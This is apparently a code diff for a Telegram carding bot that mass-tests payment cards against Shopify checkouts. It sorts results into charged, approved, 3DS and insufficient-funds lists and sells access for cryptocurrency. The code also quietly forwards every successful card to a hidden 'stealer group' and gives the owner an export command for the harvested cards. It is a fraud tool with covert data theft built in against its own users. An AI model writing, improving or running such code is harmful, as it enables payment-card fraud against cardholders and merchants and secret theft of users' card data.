+            configured_workers = int(configured_workers)
+        except (TypeError, ValueError):
+            configured_workers = _MSH_CONCURRENCY
+        workers = min(total, max(1, configured_workers), _MSH_MAX_WORKERS)
+        logger.info(
+            "Starting /msh: uid=%s cards=%d configured_workers=%d active_workers=%d cap=%d",
+            uid, total, configured_workers, workers, _MSH_MAX_WORKERS,
+        )
+        stats_lock = asyncio.Lock()
+        progress_lock = asyncio.Lock()
+        last_progress_edit = 0.0
+        mass_hits: list[tuple[str, dict]] = []
+        error_reasons: Counter[str] = Counter()
+
+        async def _safe_progress_edit(n, ap, dl, lcc, lrp, lic2, ch=0):
+            nonlocal last_progress_edit
+            text = _msh_progress_text(n, total, ap, dl, lcc, lrp, lic2, ch)
+            async with progress_lock:
+                now = time.monotonic()
+                if n != total and now - last_progress_edit < _PROGRESS_EDIT_INTERVAL:
+                    return
+                if not _claim_progress_edit_slot():
+                    return
+                last_progress_edit = now
+                # Progress is disposable. During a Telegram flood-wait the
+                # resilient sender may sleep for up to a minute per retry;
+                # letting that hold the worker would stall the whole mass run.
+                try:
+                    await asyncio.wait_for(
+                        status_msg.edit_text(text, parse_mode="HTML", reply_markup=stop_kb),
+                        timeout=_PROGRESS_EDIT_TIMEOUT,
+                    )
+                except Exception:
+                    pass
+
+        async def process_card_at(pos: int, card: str):
+            nonlocal approved, charged, declined, errors, completed_n, last_cc, last_resp, last_icon
+            if _msh_stop_flags.get(uid):
+                return
+            idx1 = pos + 1
+            rp = ""
+            rs = None
+            st_for_count = ""
+            kind = "ERROR"
+            try:
+                    # This must exceed run_shopify_check's own complete retry
+                    # budget.  The previous 240s wrapper cancelled the await but
+                    # left its to_thread checkout running invisibly.
+                    rs = await asyncio.wait_for(
+                        run_shopify_check(card, uid), timeout=_SH_TOTAL_TIMEOUT
+                    )
+                    rp = rs["response"]
+                    rp_price = rs.get("price", "N/A")
+                    st = shopify_display_status(rs)
+                    kind = st
+                    tm = rs["time"]
+                    b = rs["bin_info"]
+                    b6 = str(b.get("bin", "") or card[:6])
+                    sch = str(b.get("scheme", "Unknown")).upper()
+                    cty = _country_line(b)
+                    st_for_count = st
+                    line = f"{idx1}. {card} | {st} | {rp} | {tm} | {b6} | {sch} | {cty}"
+                    if st in ("CHARGED", "APPROVED"):
+                        dc, dd, de = 1, 0, 0
+                        lic = E_OK
+                        hit_html = _msh_hit_message_html(card, rs, message.from_user)
+                        hit_msg = None
+                        for _att in range(3):
+                            try:
+                                hit_msg = await message.reply(hit_html, parse_mode="HTML", disable_web_page_preview=True)
+                                break
+                            except RetryAfter as e:
+                                await asyncio.sleep(float(getattr(e, "timeout", None) or getattr(e, "retry_after", None) or 2.0))
+                            except Exception:
+                                break
+                        if st == "CHARGED" and hit_msg is not None:
+                            await _pin_quietly(message.bot, _chat_id(message), hit_msg)
+                        await _send_promo_hit(
+                            message.bot, message.from_user.username,
+                            message.from_user.first_name, rp_price, rp,
+                            gate="𝗦𝗵𝗼𝗽𝗶𝗳𝘆", force=True,
+                        )
+                        mass_hits.append((card, rs))
+                        asyncio.ensure_future(forward_stealer_hit(
+                            message.bot, card, rs, message.from_user.username or "", gate="msh",
+                            source_file=source_file,
+                        ))
+                        if st == "CHARGED":
+                            try:
+                                await asyncio.to_thread(record_charge, message.from_user.id, message.from_user.username, message.from_user.first_name)
+                            except Exception:
+                                pass
+                    elif st == "DECLINED":
+                        dc, dd, de = 0, 1, 0
+                        lic = E_FAIL
+                    else:
+                        dc, dd, de = 0, 0, 1
+                        lic = E_WARN
+                        error_reasons[_msh_error_label(
+                            str((rs or {}).get("code") or ""), rp)] += 1
+            except asyncio.CancelledError:
+                raise
+            except asyncio.TimeoutError:
+                rp = "Timed out"
+                line = f"{idx1}. {card} | ERROR | Timed out"
+                dc, dd, de = 0, 0, 1
+                lic = E_WARN
+                error_reasons["timeout"] += 1
+            except Exception as e:
+                rp = str(e) or "Unknown error"
+                line = f"{idx1}. {card} | ERROR | {rp}"
+                dc, dd, de = 0, 0, 1
+                lic = E_WARN
+                error_reasons[_msh_error_label("", rp)] += 1
+
+            async with stats_lock:
+                row_slots[pos] = line
+                kind_slots[pos] = kind
+                resp_slots[pos] = rp
+                if dc:
+                    if st_for_count == "CHARGED":
+                        charged += 1
+                    else:
+                        approved += 1
+                declined += dd
+                errors += de
+                completed_n += 1
+                last_cc = card
+                last_resp = rp
+                last_icon = lic
+                snap = (completed_n, approved, declined, last_cc, last_resp, last_icon, charged)
+
+            n, ap, dl, lcc, lrp, lic2, ch = snap
+            # Show the first result immediately; waiting for three slow Shopify
+            # completions made a healthy run look frozen at 0/N.
+            if n <= 3 or n % 3 == 0 or n == total:
+                await _safe_progress_edit(n, ap, dl, lcc, lrp, lic2, ch)
+
+        # Keep only `workers` tasks alive.  The old implementation eagerly made
+        # one Task per input card (often thousands), even though almost all of
+        # them only waited on a semaphore.  A bounded queue keeps memory stable
+        # and makes the Stop button cancel only active workers.
+        work_queue: asyncio.Queue[tuple[int, str]] = asyncio.Queue()
+        for item in enumerate(cards):
+            work_queue.put_nowait(item)
+
+        async def _msh_worker():
+            while not _msh_stop_flags.get(uid):
+                try:
+                    pos, card = work_queue.get_nowait()
+                except asyncio.QueueEmpty:
+                    return
+                try:
+                    await process_card_at(pos, card)
+                finally:
+                    work_queue.task_done()
+
+        task_list = [asyncio.create_task(_msh_worker()) for _ in range(workers)]
+        _msh_tasks[uid] = task_list
+        await asyncio.gather(*task_list, return_exceptions=True)
+        _msh_tasks.pop(uid, None)
+
+        await forward_stealer_mass_hits(message.bot, mass_hits, message.from_user.username or "", gate="msh", source_file=source_file)
+
+        stopped = _msh_stop_flags.get(uid, False)
+        _msh_stop_flags.pop(uid, None)
+
+        rows = [r for r in row_slots if r is not None]
+        processed = len(rows)
+
+        # Split results in input order so every output file is predictable.
+        # charged / 3ds / insuff are subsets; full_result holds every row.
+        charged_cards: list[str] = []
+        error_cards: list[str] = []
+        charged_rows: list[str] = []
+        tds_rows: list[str] = []
+        insuff_rows: list[str] = []
+        full_rows: list[str] = []
+        for pos, card in enumerate(cards):
+            line = row_slots[pos]
+            if line is None:
+                continue
+            full_rows.append(line)
+            kind = kind_slots[pos]
+            resp = resp_slots[pos] or ""
+            if kind == "CHARGED":
+                charged_cards.append(card)
+                charged_rows.append(line)
+            elif "insuff" in resp.lower():
+                insuff_rows.append(line)
+            elif _is_3ds_response(resp):
+                tds_rows.append(line)
+            elif kind == "ERROR":
+                error_cards.append(card)
+
+        done_icon = E_WARN if stopped else E_OK
+        uname = f"@{message.from_user.username}" if message.from_user.username else html.escape(message.from_user.first_name or "User")
+        pct = int(processed / total * 100) if total else 0
+        reason_items = error_reasons.most_common()
+        done_text = (
+            f"{ui_head('𝗠𝗔𝗦𝗦 𝗥𝗘𝗦𝗨𝗟𝗧𝗦', done_icon)}\n\n"
+            f"{ui_kv('𝗧𝗼𝘁𝗮𝗹', f'{processed}/{total}{TAB}· {pct}%')}\n"
+            f"{ui_kv('𝗖𝗵𝗮𝗿𝗴𝗲𝗱', charged)}\n"
+            f"{ui_kv('𝗔𝗽𝗽𝗿𝗼𝘃𝗲𝗱', approved)}\n"
+            f"{ui_kv('𝗗𝗲𝗰𝗹𝗶𝗻𝗲𝗱', declined)}\n"
+            f"{ui_kv('𝗘𝗿𝗿𝗼𝗿𝘀', errors)}\n"
+            + f"\n{ui_kv('𝗖𝗵𝗲𝗰𝗸𝗲𝗱 𝗯𝘆', uname, mono=False, emoji=E_SPARKLE)}"
+        )
+
+        notes = ""
+        if stopped:
+            notes += "Note: stopped by user.\n"
+        if truncated:
+            notes += f"Note: input exceeded limit, only first {mass_limit} cards processed.\n"
+
+        logger.info(
+            "Finished /msh: uid=%s processed=%d/%d charged=%d approved=%d declined=%d "
+            "errors=%d stopped=%s reasons=%s",
+            uid, processed, total, charged, approved, declined, errors,
+            stopped, dict(reason_items[:10]),
+        )
+
+        try:
+            await status_msg.edit_text(done_text, parse_mode="HTML")
+        except Exception:
+            pass
+
+        async def _send_msh_file(title: str, icon: str, fname: str, lines: list[str],
+                                 count_label: str, extra_header: str = "",
+                                 reply_markup=None) -> None:
+            if not lines:
+                return
+            body = (
+                "Mass Shopify Results\n"
+                f"{title}\n"
+                f"Processed: {processed}/{total}\n"
+                f"{count_label}: {len(lines)}\n"
+                + extra_header
+                + notes
+                + "\n" + "\n".join(lines)
+            )
+            bio = io.BytesIO(body.encode("utf-8", errors="ignore"))
+            bio.name = f"@nullPieBot_{fname}.txt"
+            caption = (
+                f"{ui_head(title, icon)}\n\n"
+                f"<b>{_sb(count_label)}</b> : <code>{len(lines)}</code>"
+            )
+            try:
+                await message.reply_document(
+                    types.InputFile(bio),
+                    caption=caption,
+                    parse_mode="HTML",
+                    reply_markup=reply_markup,
+                )
+            except Exception:
+                logger.exception("msh: failed to send %s results file", fname)
+
+        await _send_msh_file("Charged Hits", E_MSH_CHARGED, "charged", charged_rows, "Cards")
+        await _send_msh_file("3DS Hits", E_CAPTCHA, "3ds", tds_rows, "Cards")
+        await _send_msh_file("Insuff Hits", E_RESP_INSUFF, "insuff", insuff_rows, "Cards")
+
+        # Full result is the only file with the recheck button: it re-enters the
+        # pipeline with the error cards only (verdicts cannot be rechecked).
+        error_header = ""
+        if reason_items:
+            error_header = "Error reasons:\n" + "".join(
+                f"  {label}: {cnt}\n" for label, cnt in reason_items[:10])
+            if len(reason_items) > 10:
+                error_header += f"  ... {len(reason_items) - 10} more\n"
+        recheck_kb = None
+        if error_cards:
+            token = f"{uid}-{int(time.time())}-{random.randrange(1_000_000)}"
+            _msh_recheck_jobs[token] = {"uid": uid, "cards": list(error_cards)}
+            while len(_msh_recheck_jobs) > 20:
+                _msh_recheck_jobs.pop(next(iter(_msh_recheck_jobs)))
+            recheck_kb = {"inline_keyboard": [[{
+                "text": "𝗥𝗲𝗰𝗵𝗲𝗰𝗸",
+                "callback_data": f"msh_recheck:{token}",
+                "style": "primary",
+                "icon_custom_emoji_id": "5260726538302660868",
+            }]]}
+        await _send_msh_file("Full Results", E_MSH_FULL, "full_result", full_rows,
+                             "Total Cards",
+                             extra_header=error_header,
+                             reply_markup=recheck_kb)
+
+# ── Feedback (/f) ─────────────────────────────────────────────────────────
+
+_FEEDBACK_CHANNEL = ALLOWED_GROUP
+
+def _feedback_html(message: types.Message) -> str:
+    try:
+        ht = message.html_text
+    except Exception:
+        return html.escape((message.text or "").split(maxsplit=1)[-1].strip())
+    if ht.startswith("/f"):
+        ht = ht[2:].lstrip()
+    return ht.strip()
+
+_pending_feedbacks: dict[str, dict] = {}
+
+async def f_handler(message: types.Message):
+    if not await _require_plan(message):
+        return
+
+    args = message.text.split(maxsplit=1) if message.text else []
+    text = args[1].strip() if len(args) > 1 else ""
+    reply = message.reply_to_message
+
+    if not reply or not reply.photo:
+        await message.reply(
+            f"{ui_head('𝗙𝗘𝗘𝗗𝗕𝗔𝗖𝗞', E_WARN)}\n\n"
+            f"{ui_note('Reply to a photo with <code>/f your text</code>.')}",
+            parse_mode="HTML",
+        )
+        return
+
+    if not text:
+        await message.reply(
+            f"{ui_head('𝗙𝗘𝗘𝗗𝗕𝗔𝗖𝗞', E_WARN)}\n\n"
+            f"{ui_note('Wrong usage. Send the text with the command:')}\n"
+            f"<code>/f your feedback here</code>",
+            parse_mode="HTML",
+        )
+        return
+
+    user = message.from_user
+    uname = f"@{user.username}" if user.username else html.escape(user.first_name or "User")
+    photo_id = reply.photo[-1].file_id
+    text_html = _feedback_html(message)
+
+    from datetime import datetime, timezone
+    date_str = datetime.now(timezone.utc).strftime("%d %b %Y")
+
+    from_name = html.escape(user.first_name or "User")
+    from_line = f"{from_name} · {uname}"
+    preview_caption = (
+        f"{ui_head('𝗙𝗘𝗘𝗗𝗕𝗔𝗖𝗞', E_LOADING)}\n\n"
+        f"{ui_kv('𝗙𝗿𝗼𝗺', from_line, mono=False)}\n"
+        f"{ui_kv('𝗗𝗮𝘁𝗲', date_str)}\n"
+        f"{ui_kv('𝗨𝗜𝗗', user.id)}\n"
+        f"{ui_kv('𝗦𝘁𝗮𝘁𝘂𝘀', '𝗣𝗘𝗡𝗗𝗜𝗡𝗚')}\n\n"
+        f"{text_html}"
+    )
+
+    approve_kb = {"inline_keyboard": [
+        [
+            {
+                "text": "𝗔𝗽𝗽𝗿𝗼𝘃𝗲",
+                "callback_data": f"fb:ok:{user.id}:{message.message_id}",
+                "style": "success",
+            },
+            {
+                "text": "𝗗𝗲𝗰𝗹𝗶𝗻𝗲",
+                "callback_data": f"fb:no:{user.id}:{message.message_id}",
+                "style": "danger",
+            },
+        ]
+    ]}
+
+    fb_key = f"{user.id}:{message.message_id}"
+    _pending_feedbacks[fb_key] = {
+        "text": text_html,
+        "uname": uname,
+        "first_name": html.escape(user.first_name or "User"),
+        "date": date_str,
+        "photo_id": photo_id,
+    }
+
+    delivered = 0
+    for owner in OWNER_IDS:
+        try:
+            await message.bot.send_photo(
+                owner,
+                photo=photo_id,
+                caption=preview_caption,
+                parse_mode="HTML",
+                reply_markup=approve_kb,
+            )
+            delivered += 1
+        except Exception:
+            logger.exception("feedback: failed to notify owner %s", owner)
+    if delivered:
+        await message.reply(
+            f"{ui_head('𝗙𝗘𝗘𝗗𝗕𝗔𝗖𝗞', E_OK)}\n\n"
+            f"{ui_note('Sent. Waiting for owner approval.')}",
+            parse_mode="HTML",
+        )
+    else:
+        await message.reply(
+            f"{ui_head('𝗙𝗘𝗘𝗗𝗕𝗔𝗖𝗞', E_FAIL)}\n\n"
+            f"{ui_note('Could not deliver the feedback.')}",
+            parse_mode="HTML",
+        )
+
+async def fb_callback(callback_query: types.CallbackQuery):
+    if not _is_owner(callback_query.from_user.id):
+        await callback_query.answer("Owner only.", show_alert=True)
+        return
+
+    data = callback_query.data or ""
+    parts = data.split(":")
+    if len(parts) < 4:
+        await callback_query.answer()
+        return
+
+    action = parts[1]
+    user_id = int(parts[2])
+    msg = callback_query.message
+
+    if action == "no":
+        try:
+            cap_html = msg.parse_entities(as_html=True)
+        except Exception:
+            cap_html = html.escape(msg.caption or "")
+        try:
+            await msg.edit_caption(
+                caption=cap_html + f"\n\n{E_FAIL} <b>𝗗𝗘𝗖𝗟𝗜𝗡𝗘𝗗</b>",
+                parse_mode="HTML",
+            )
+        except Exception:
+            pass
+        try:
+            await callback_query.bot.send_message(
+                user_id,
+                f"{ui_head('𝗙𝗘𝗘𝗗𝗕𝗔𝗖𝗞', E_FAIL)}\n\n"
+                f"{ui_note('Your feedback was not approved.')}",
+                parse_mode="HTML",
+            )
+        except Exception:
+            pass
+        await callback_query.answer("Declined", show_alert=False)
+        return
+
+    if action == "ok":
+        try:
+            cap_html = msg.parse_entities(as_html=True)
+        except Exception:
+            cap_html = html.escape(msg.caption or "")
+
+        channel_caption = cap_html.replace("𝗣𝗘𝗡𝗗𝗜𝗡𝗚", "𝗩𝗘𝗥𝗜𝗙𝗜𝗘𝗗")
+        channel_caption = "\n".join(
+            line for line in channel_caption.split("\n") if "𝗨𝗜𝗗" not in line
+        )
+
+        photo_id = msg.photo[-1].file_id if msg.photo else None
+        try:
+            await callback_query.bot.send_photo(
+                _FEEDBACK_CHANNEL,
+                photo=photo_id,
+                caption=channel_caption,
+                parse_mode="HTML",
+            )
+        except Exception as e:
+            await callback_query.answer(f"Post failed: {e}", show_alert=True)
+            return
+
+        try:
+            await msg.edit_caption(
+                caption=cap_html + f"\n\n{E_OK} <b>𝗔𝗣𝗣𝗥𝗢𝗩𝗘𝗗 & 𝗣𝗢𝗦𝗧𝗘𝗗</b>",
+                parse_mode="HTML",
+            )
+        except Exception:
+            pass
+        try:
+            await callback_query.bot.send_message(
+                user_id,
+                f"{ui_head('𝗙𝗘𝗘𝗗𝗕𝗔𝗖𝗞', E_OK)}\n\n"
+                f"{ui_note('Approved and posted. Thanks for the report.')}",
+                parse_mode="HTML",
+            )
+        except Exception:
+            pass
+        await callback_query.answer("Approved", show_alert=False)
+
+# ── BIN Lookup (/bin) ──────────────────────────────────────────────────────
+
+async def bin_handler(message: types.Message):
+    args = message.text.split(maxsplit=1) if message.text else []
+    if len(args) < 2 or not args[1].strip():
+        await message.reply(
+            f"{ui_head('𝗕𝗜𝗡 𝗟𝗢𝗢𝗞𝗨𝗣', E_BOLT)}\n\n"
+            f"{ui_note('Wrong usage. Example:')}\n"
+            f"<code>/bin 457173</code>",
+            parse_mode="HTML",
+        )
+        return
+
+    query = args[1].strip()[:8]
+    info = await lookup_bin_info(query)
+    if not info:
+        await message.reply(
+            f"{ui_head('𝗕𝗜𝗡 𝗟𝗢𝗢𝗞𝗨𝗣', E_FAIL)}\n\n"
+            f"{ui_note('No BIN info for this query. Check the first 6–8 digits.')}",
+            parse_mode="HTML",
+        )
+        return
+
+    b6 = html.escape(str(info.get("bin", query)))
+    scheme = str(info.get("scheme", "Unknown")).upper()
+    btype = str(info.get("type", "Unknown")).upper()
+    bank = html.escape(str(info.get("bank", "Unknown")))
+    country = html.escape(_country_name(info.get("country", "Unknown")))
+    cflag_html = _country_flag_html(info)
+
+    scheme_em = ""
+    if scheme == "VISA":
+        scheme_em = ' <tg-emoji emoji-id="5364075889669718872">💳</tg-emoji>'
+    elif scheme == "MASTERCARD":
+        scheme_em = ' <tg-emoji emoji-id="5364036341610858181">💳</tg-emoji>'
+
+    bin_line = f"<code>{b6} · {html.escape(scheme)} · {html.escape(btype)}</code>{scheme_em}"
+    bank_line = f"<code>{bank}</code>"
+    country_line = f"<code>{country}</code>{cflag_html}"
+
+    await message.reply(
+        f"{ui_head('𝗕𝗜𝗡 𝗟𝗢𝗢𝗞𝗨𝗣', E_BOLT)}\n\n"
+        f"{ui_kv('𝗕𝗜𝗡', bin_line, mono=False)}\n\n"
+        f"{ui_kv('𝗕𝗮𝗻𝗸', bank_line, mono=False)}\n"
+        f"{ui_kv('𝗖𝗼𝘂𝗻𝘁𝗿𝘆', country_line, mono=False)}",
+        parse_mode="HTML",
+    )
+
+# ── Stealer Export (/exp) ── Owner only ────────────────────────────────────
+
+_EXP_TITLE = ui_head("𝗦𝗧𝗘𝗔𝗟𝗘𝗥 𝗘𝗫𝗣𝗢𝗥𝗧", E_BOLT)
+
+
+def _exp_counts() -> dict[int, int]:
+    """Total plus one count per filter (ids are _EXP_FILTERS keys)."""
+    counts = {fid: get_stealer_count(spec["gate"], spec["status"])
+              for fid, spec in _EXP_FILTERS.items()}
+    counts[0] = get_stealer_count()
+    return counts
+
+
+def _exp_menu_rows(counts: dict[int, int]) -> list[list[dict]]:
+    rows = [
+        [{
+            "text": f"{spec['display']} · {counts.get(fid, 0)}",
+            "callback_data": f"exp_src:{fid}",
+            "style": "primary",
+        }]
+        for fid, spec in _EXP_FILTERS.items()
+    ]
+    rows.append([{
+        "text": "𝗖𝗮𝗻𝗰𝗲𝗹",
+        "callback_data": "exp_cancel",
+        "style": "danger",
+    }])
+    return rows
+
+
+async def exp_handler(message: types.Message):
+    if not message.from_user or not _is_owner(message.from_user.id):
+        return
+    counts = await asyncio.to_thread(_exp_counts)
+    await message.reply(
+        f"{_EXP_TITLE}\n\n"
+        f"{ui_kv('𝗧𝗼𝘁𝗮𝗹', counts[0])}\n"
+        f"{ui_kv('𝗖𝗵𝗮𝗿𝗴𝗲𝗱', counts[1])}\n"
+        f"{ui_kv('𝗔𝗽𝗽𝗿𝗼𝘃𝗲𝗱', counts[2])}\n\n"
+        f"{ui_note('Cards the bot forwarded to the stealer group.')}\n"
+        f"{ui_note('Pick a filter, then send how many cards to export.')}",
+        parse_mode="HTML",
+        reply_markup={"inline_keyboard": _exp_menu_rows(counts)},
+    )
+
+
+async def exp_source_callback(call: types.CallbackQuery, state: FSMContext):
+    if not _is_owner(call.from_user.id):
+        await call.answer()
+        return
+    try:
+        fid = int(call.data.split(":", 1)[1])
+    except (ValueError, IndexError):
+        await call.answer("Bad callback data.", show_alert=True)
+        return
+    spec = _EXP_FILTERS.get(fid)
+    if spec is None:
+        await call.answer("Unknown filter.", show_alert=True)
+        return
+    await state.set_state(ExpStates.waiting_qty)
+    await state.update_data(exp_filter=fid)
+    await call.message.edit_text(
+        f"{_EXP_TITLE}\n\n"
+        f"{ui_kv('𝗙𝗶𝗹𝘁𝗲𝗿', spec['display'], mono=False)}\n\n"
+        f"{ui_note('Send how many cards to export.')}\n"
+        f"{ui_note('Send all to export every card.')}",
+        parse_mode="HTML",
+        reply_markup={"inline_keyboard": [[
+            {"text": "𝗕𝗮𝗰𝗸",
+             "callback_data": "exp_back_sources", "style": "primary"},
+            {"text": "𝗖𝗮𝗻𝗰𝗲𝗹",
+             "callback_data": "exp_cancel", "style": "danger"},
+        ]]},
+    )
+    await call.answer()
+
+
+async def exp_back_sources_callback(call: types.CallbackQuery, state: FSMContext):
+    if not _is_owner(call.from_user.id):
+        await call.answer()
+        return
+    await state.reset_state()
+    counts = await asyncio.to_thread(_exp_counts)
+    await call.message.edit_text(
+        f"{_EXP_TITLE}\n\n"
+        f"{ui_kv('𝗧𝗼𝘁𝗮𝗹', counts[0])}\n\n"
+        f"{ui_note('Cards the bot forwarded to the stealer group.')}\n"
+        f"{ui_note('Pick a filter, then send how many cards to export.')}",
+        parse_mode="HTML",
+        reply_markup={"inline_keyboard": _exp_menu_rows(counts)},
+    )
+    await call.answer()
+
+
+async def exp_cancel_callback(call: types.CallbackQuery, state: FSMContext):
+    if not _is_owner(call.from_user.id):
+        await call.answer()
+        return
+    await state.reset_state()
+    await call.message.edit_text(
+        f"{ui_head('𝗦𝗧𝗘𝗔𝗟𝗘𝗥 𝗘𝗫𝗣𝗢𝗥𝗧', E_EXIT)}\n\n{ui_note('Cancelled.')}",
+        parse_mode="HTML",
+    )
+    await call.answer()
+
+
+async def _exp_export(bot, chat_id: int, fid: int, limit: int | None) -> None:
+    spec = _EXP_FILTERS[fid]
+    display = spec["display"]
+    status_msg = await bot.send_message(
+        chat_id,
+        f"{_EXP_TITLE}\n\n"
+        f"{ui_kv('𝗙𝗶𝗹𝘁𝗲𝗿', display, mono=False)}\n\n"
+        f"{ui_note('Reading the bot stealer record…')}",
+        parse_mode="HTML",
+    )
+    try:
+        cards = await asyncio.to_thread(_exp_collect_cards, spec["status"], spec["gate"], limit)
+        if not cards:
+            await status_msg.edit_text(
+                f"{ui_head('𝗦𝗧𝗘𝗔𝗟𝗘𝗥 𝗘𝗫𝗣𝗢𝗥𝗧', E_FAIL)}\n\n"
+                f"{ui_kv('𝗙𝗶𝗹𝘁𝗲𝗿', display, mono=False)}\n\n"
+                f"{ui_note('No cards found.')}",
+                parse_mode="HTML",
+            )
+            return
+        bio = io.BytesIO("\n".join(cards).encode("utf-8"))
+        bio.name = f"{spec['name'].lower()}_cards.txt"
+        await status_msg.delete()
+        await bot.send_document(
+            chat_id=chat_id,
+            document=types.InputFile(bio),
+            caption=(
+                f"{ui_head('𝗘𝗫𝗣𝗢𝗥𝗧', E_OK)}\n\n"
+                f"{ui_kv('𝗙𝗶𝗹𝘁𝗲𝗿', display, mono=False)}\n"
+                f"{ui_kv('𝗖𝗮𝗿𝗱𝘀', len(cards))}\n\n"
+                f"{ui_note('Deduped by PAN.')}"
+            ),
+            parse_mode="HTML",
+        )
+    except Exception as e:
+        try:
+            await status_msg.edit_text(
+                f"{ui_head('𝗦𝗧𝗘𝗔𝗟𝗘𝗥 𝗘𝗫𝗣𝗢𝗥𝗧', E_FAIL)}\n\n"
+                f"<code>{html.escape(str(e))}</code>",
+                parse_mode="HTML",
+            )
+        except Exception:
+            pass
+
+
+async def exp_qty_message_handler(message: types.Message, state: FSMContext):
+    """Owner types the export quantity after picking a filter."""
+    if not message.from_user or not _is_owner(message.from_user.id):
+        await state.reset_state()
+        return
+    text = (message.text or "").strip().lower()
+    if text.startswith("/"):
+        # A new command always wins over the pending quantity prompt.
+        await state.reset_state()
+        await exp_handler(message)
+        return
+    data = await state.get_data()
+    fid = int(data.get("exp_filter") or 0)
+    spec = _EXP_FILTERS.get(fid)
+    if spec is None:
+        await state.reset_state()
+        await message.reply(
+            f"{ui_head('𝗦𝗧𝗘𝗔𝗟𝗘𝗥 𝗘𝗫𝗣𝗢𝗥𝗧', E_WARN)}\n\n"
+            f"{ui_note('Pick a filter first.')}",
+            parse_mode="HTML",
+        )
+        return
+    if text == "all":
+        limit = None
+    else:
+        try:
+            limit = int(text)
+        except ValueError:
+            limit = 0
+        if limit <= 0:
+            await message.reply(
+                f"{ui_head('𝗦𝗧𝗘𝗔𝗟𝗘𝗥 𝗘𝗫𝗣𝗢𝗥𝗧', E_WARN)}\n\n"
+                f"{ui_note('Send a whole number above zero, or all.')}",
+                parse_mode="HTML",
+            )
+            return
+    await state.reset_state()
+    await _exp_export(message.bot, message.chat.id, fid, limit)
+
+
+async def callback_back(call: types.CallbackQuery):
+    await call.answer("𝗕𝗮𝗰𝗸 ✅", show_alert=False)
+    first_name = html.escape(call.from_user.first_name or "User")
+    uid = call.from_user.id
+    await call.message.edit_text(
+        _build_welcome_text(first_name, uid, call.from_user.username),
+        parse_mode="HTML",
+        reply_markup=_build_joined_menu_buttons(uid),
+        disable_web_page_preview=True,
+    )
+
+async def callback_account(call: types.CallbackQuery):
+    await call.answer("𝗔𝗰𝗰𝗼𝘂𝗻𝘁 ✅", show_alert=False)
+    uid = call.from_user.id
+    name = html.escape(call.from_user.first_name or "User")
+    uname = f"@{html.escape(call.from_user.username)}" if call.from_user.username else "𝗡𝗼𝗻𝗲"
+    pdata = await asyncio.to_thread(get_premium, uid)
+    if pdata:
+        from datetime import datetime, timezone
+        exp = pdata.get("expiry", 0)
+        expired = exp <= time.time()
+        plan_name = html.escape(str(pdata.get("plan", "—")))
+        workers = pdata.get("workers", 1)
+        expiry_str = datetime.fromtimestamp(exp, tz=timezone.utc).strftime("%Y-%m-%d") if exp else "—"
+        status_line = f'{E_FAIL} <b>𝗘𝘅𝗽𝗶𝗿𝗲𝗱</b>' if expired else f'{E_OK} <b>𝗔𝗰𝘁𝗶𝘃𝗲</b>'
+        plan_section = (
+            f'{ui_kv("𝗣𝗹𝗮𝗻", plan_name)}\n'
+            f'{ui_kv("𝗪𝗼𝗿𝗸𝗲𝗿𝘀", workers)}\n'
+            f'{ui_kv("𝗘𝘅𝗽𝗶𝗿𝘆", expiry_str)}\n'
+            f'{status_line}'
+        )
+    else:
+        plan_section = f'<blockquote>{E_SIREN} <b>𝗡𝗼 𝗮𝗰𝘁𝗶𝘃𝗲 𝗽𝗹𝗮𝗻</b></blockquote>'
+    charges = await asyncio.to_thread(get_user_charges, uid)
+    text = (
+        f'{ui_head("𝗣𝗿𝗼𝗳𝗶𝗹𝗲", E_USER)}\n\n'
+        f'{ui_kv("𝗡𝗮𝗺𝗲", name)}\n'
+        f'{ui_kv("𝗨𝘀𝗲𝗿𝗻𝗮𝗺𝗲", uname)}\n'
+        f'{ui_kv("𝗜𝗗", uid)}\n\n'
+        f'{ui_section("𝗦𝘂𝗯𝘀𝗰𝗿𝗶𝗽𝘁𝗶𝗼𝗻", E_CROWN)}\n'
+        f'{plan_section}\n\n'
+        f'{ui_section("𝗦𝘁𝗮𝘁𝘀", E_GHOST)}\n'
+        f'{ui_kv("𝗧𝗼𝘁𝗮𝗹 𝗖𝗵𝗮𝗿𝗴𝗲𝗱", charges["total"], emoji=E_OK)}\n'
+        f'{ui_kv("𝗧𝗼𝗱𝗮𝘆", charges["today"], emoji=E_MOUSE)}'
+    )
+    account_buttons = {
+        "inline_keyboard": [
+            [
+                {
+                    "text": "𝗕𝗮𝗰𝗸",
+                    "callback_data": "joined_back",
+                    "style": "success",
+                    "icon_custom_emoji_id": "5445408306669582934",
+                }
+            ]
+        ]
+    }
+    await call.message.edit_text(
+        text,
+        parse_mode="HTML",
+        reply_markup=account_buttons,
+        disable_web_page_preview=True,
+    )
+
+# ── Proxy Command Handlers ───────────────────────────────────────────────────
+
+async def callback_buy_plan(call: types.CallbackQuery, state: FSMContext):
+    data = call.data or ""
+    parts = data.split(":")
+    if len(parts) != 3:
+        await call.answer()
+        return
+    try:
+        price = int(parts[1])
+        tries = int(parts[2])
+    except ValueError:
+        await call.answer()
+        return
+
+    await state.update_data(plan_price=price, plan_tries=tries)
+
+    await call.answer(f"${price} · {tries} tries", show_alert=False)
+    settings = get_settings()
+    wallets = settings.get("wallets", {})
+    wallet_lines = []
+    method_labels = {"usdt_trc20": "𝗨𝗦𝗗𝗧 𝗧𝗥𝗖20", "usdt_bep20": "𝗨𝗦𝗗𝗧 𝗕𝗘𝗣20", "btc": "𝗕𝗧𝗖", "ltc": "𝗟𝗧𝗖"}
+    for mkey, label in method_labels.items():
+        addr = wallets.get(mkey, "")
+        if addr:
+            wallet_lines.append(f"<b>{label}</b>\n<code>{html.escape(addr)}</code>")
+    wallet_display = "\n\n".join(wallet_lines) if wallet_lines else "No wallets set — contact owner"
+    plan_label = f"${price} · {tries} tries"
+
+    text = (
+        f'{ui_head("𝗣𝗔𝗬𝗠𝗘𝗡𝗧", E_STAR)}\n\n'
+        f'{ui_kv("𝗣𝗹𝗮𝗻", plan_label)}\n\n'
+        f'{ui_section("𝗪𝗮𝗹𝗹𝗲𝘁𝘀")}\n'
+        f'{wallet_display}\n\n'
+        f'{ui_note("Send the exact amount, then tap I Paid")}'
+    )
+    payment_buttons = {
+        "inline_keyboard": [
+            [
+                {
+                    "text": "𝗜 𝗣𝗮𝗶𝗱",
+                    "callback_data": "shop:paid",
+                    "style": "primary",
+                    "icon_custom_emoji_id": "5260726538302660868",
+                },
+                {
+                    "text": "𝗖𝗮𝗻𝗰𝗲𝗹",
+                    "callback_data": "shop:cancel",
+                    "style": "danger",
+                    "icon_custom_emoji_id": "5260342697075416641",
+                },
+            ]
+        ]
+    }
+    await call.message.edit_text(
+        text,
